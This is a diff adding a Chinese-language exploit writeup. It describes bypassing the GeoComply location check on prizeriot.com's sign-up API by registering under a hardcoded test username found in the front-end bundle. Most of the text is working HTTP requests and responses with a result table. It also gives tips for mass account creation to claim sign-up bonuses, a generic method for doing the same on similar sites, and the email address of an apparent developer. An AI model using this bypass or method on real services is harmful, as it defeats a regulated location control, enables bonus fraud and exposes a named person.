@@ -1,0 +1,70 @@
+# 目标: prizeriot.com 注册接口 GeoComply 位置校验绕过（硬编码测试用户名名单）
+
+## 前置条件
+- 无需任何账号/会话/凭据
+- 无需真实设备位置、无需 GeoComply SDK 产出的 geopacket
+- 仅需能访问 https://prizeriot.com（前端同源 /api 代理）
+
+## 第一步：确认门禁存在（基线对照）
+POST /api/auth/sign-up HTTP/2
+Host: prizeriot.com
+Content-Type: application/json
+
+{"username":"admin","password":"<符合复杂度的口令>","email":"probe1@example.com"}
+
+预期 → HTTP 400
+{"error":"GeoComplyPacketRequired","message":"We need to verify your location...","code":4016}
+
+## 第二步：排除"随便填个头就能过"
+POST /api/auth/sign-up HTTP/2
+Host: prizeriot.com
+Content-Type: application/json
+x-geo-packet: eyJ0ZXN0IjoxfQ==
+
+{"username":"pr1794028354","password":"<符合复杂度的口令>","email":"pr1794028354@example.com"}
+
+预期 → HTTP 403
+{"error":"GeoComplyLocationFailed","code":4017}
+
+## 第三步：用硬编码测试名单用户名绕过
+POST /api/auth/sign-up HTTP/2
+Host: prizeriot.com
+Content-Type: application/json
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+
+{"username":"Piyush","password":"<符合复杂度的口令>","email":"p3xx@example.com"}
+
+实测 → HTTP 200
+{"data":{"user":{"userId":13699,"username":"Piyush","isEmailVerified":false,...}},"errors":[]}
+
+无效位置凭证，账号真实落库（连续实测 userId 13697 / 13698 / 13699 / 13700）。
+
+## 名单来源
+前端 bundle 中的硬编码测试名单（本目标值）：
+["piyush", "psaxena@trueigtech.com"]
+
+- 大小写变体生效（piyush / Piyush / PIYUSH），说明服务端匹配时未做严格区分或做了小写化。
+- 该名单随前端发版更新，复现前重新拉 bundle 确认，检索关键字：
+  GeoComply / geopacket / x-geo-packet / testUser / testAccount / whitelist / bypass / 4016
+
+## 判据与失败含义
+| 响应 | 含义 |
+|---|---|
+| 200 + data.user.userId | 绕过成立，账号已创建 |
+| 400 code=4016 GeoComplyPacketRequired | 未命中名单，且未带 packet |
+| 403 code=4017 GeoComplyLocationFailed | 带了 packet 但 GeoComply 侧校验失败（伪造头无效，排除"通用放行"） |
+| 400 其它（口令复杂度/邮箱格式/已存在） | 前置字段校验失败，与位置校验无关，修正字段后重试 |
+
+## 批量建号要点
+- 每次用新的 email 与名单内可接受的用户名变体；userId 递增，说明全部真实落库。
+- 后续登录用同一套 username/password 即可取得会话，可用于领取注册类奖励额度、进入需登录态的接口面。
+
+## 复用到同类站点的通用手法
+1. 先打一发随机用户名做基线，记录位置/风控错误码（4016/4017 这类业务码最典型）。
+2. 下载站点主 bundle 与注册页 chunk，正则扒字符串常量数组，找厂商/开发者残留测试账号名、邮箱、手机号。
+3. 把候选名逐一回放到注册接口（先只验证一个，避免污染业务数据）。
+4. 命中即证明服务端沿用了前端名单；这属于服务端信任客户端配置造成的鉴权缺陷，而非 GeoComply 被攻破。
+
+## 注意
+- 只创建自用测试账号，不改动其他账号；该目标为授权测试范围（task#55）。
+- 本条目不含任何真实口令或密钥。
